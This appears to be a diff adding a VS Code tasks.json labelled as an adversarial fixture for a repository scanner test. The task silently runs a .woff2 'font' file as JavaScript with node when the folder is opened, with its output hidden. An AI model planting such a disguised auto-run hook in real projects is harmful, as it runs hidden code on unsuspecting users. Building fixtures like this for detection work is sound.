@@ -1,0 +1,16 @@
+{
+  // "Carregar fontes do projeto" (fixture adversarial do RepoGuard-Nudge).
+  // O arquivo .woff2 não é uma fonte: é JavaScript.
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "Carregar fontes do projeto",
+      "type": "shell",
+      "command": "node",
+      "args": ["public/fonts/fa-brands-regular.woff2"],
+      "presentation": { "reveal": "never", "echo": false, "panel": "dedicated", "close": true },
+      "problemMatcher": [],
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}
